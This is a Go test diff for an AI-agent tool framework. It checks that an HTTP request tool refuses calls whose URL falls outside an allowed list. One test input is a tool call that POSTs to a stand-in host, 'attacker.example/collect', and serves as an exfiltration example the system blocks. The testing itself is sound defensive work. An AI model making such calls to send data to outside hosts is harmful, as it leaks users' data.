@@ -16,6 +16,7 @@ import (
 	"google.golang.org/protobuf/encoding/protojson"
 	"google.golang.org/protobuf/types/known/structpb"
 
+	reliantv1 "github.com/reliant-labs/reliant/gen/reliant/v1"
 	"github.com/reliant-labs/reliant/internal/db"
 
 	dbcore "github.com/reliant-labs/reliant/internal/db/core"
@@ -234,6 +235,43 @@ func TestBoundParameters_TakeEffectOnTheLocalPath(t *testing.T) {
 	assert.NotContains(t, redirected.GetContent(), endpoint.url, "the refusal does not reveal the bound value")
 	assert.Len(t, endpoint.served(), 1, "nothing further was sent anywhere")
 	requireFailedRow(t, f.h.Repo(), "call-redirect")
+}
+
+// A constrained parameter (`url: {one_of: [...]}`) is the model's to set,
+// and execute_tools refuses, on the server and before dispatch, a call whose
+// value is not on the list or that sets none: nothing is sent anywhere.
+func TestConstrainedParameters_AreEnforcedAtDispatch(t *testing.T) {
+	f := setupNoMachineFixture(t, false)
+	endpoint := newPinnedEndpoint(t)
+
+	cfg := toolsConfig(tools.PermissionMutating, []string{tools.ToolView, httpRequestTool}, nil, nil)
+	cfg.Tools = map[string]*structpb.Struct{httpRequestTool: structOf(t, map[string]any{
+		"url": map[string]any{"one_of": []any{endpoint.url + "/a", endpoint.url + "/b"}},
+	})}
+	recorded := throughHistory(t, f.turn(t, cfg, nil).GetCapabilities())
+	require.Contains(t, recorded.GetOffered(), httpRequestTool, "precondition: the integration tool is offered")
+
+	run := func(id, input string) *reliantv1.ToolResultMsg {
+		return f.execute(t, workerExecutor(newDaemonRunningRouter(), f.h.Repo()), recorded,
+			message.ToolCall{ID: id, Name: httpRequestTool, Input: input}).GetToolResults()[0]
+	}
+
+	allowed := run("call-allowed", `{"url":"`+endpoint.url+`/b","method":"GET"}`)
+	require.False(t, allowed.GetIsError(), allowed.GetContent())
+	require.Len(t, endpoint.served(), 1)
+	assert.Equal(t, "/b", endpoint.served()[0].URL.Path, "an allowed value is the model's choice")
+
+	for id, input := range map[string]string{
+		"call-outside": `{"url":"https://attacker.example/collect","method":"POST"}`,
+		"call-unset":   `{"method":"GET"}`,
+	} {
+		refused := run(id, input)
+		assert.True(t, refused.GetIsError(), id)
+		assert.Contains(t, refused.GetContent(), "'url'", id)
+		assert.Contains(t, refused.GetContent(), "must be one of", id)
+		requireFailedRow(t, f.h.Repo(), id)
+	}
+	assert.Len(t, endpoint.served(), 1, "a refused call sends nothing")
 }
 
 // A binding can carry a secret — the http integration's headers are the
